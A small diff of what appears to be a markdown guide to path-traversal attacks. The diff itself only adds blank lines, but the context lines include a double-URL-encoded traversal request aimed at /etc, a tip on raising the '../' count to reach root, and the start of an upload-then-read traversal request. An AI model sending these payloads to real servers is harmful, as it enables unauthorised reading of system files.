@@ -25,6 +25,7 @@ Host: target
 ```
 
 Directory listing (Java-specific):
+
 ```http
 GET /..%252F..%252F..%252F..%252F..%252F..%252Fetc%23foo/development HTTP/1.1
 Host: target
@@ -42,6 +43,7 @@ Increase `../` count to root. Case-sensitivity test confirms Windows.
 ### Technique 4: Upload-then-Read Traversal
 
 After upload, modify filename in read request:
+
 ```http
 POST /DataImport.view HTTP/1.1
 Host: target
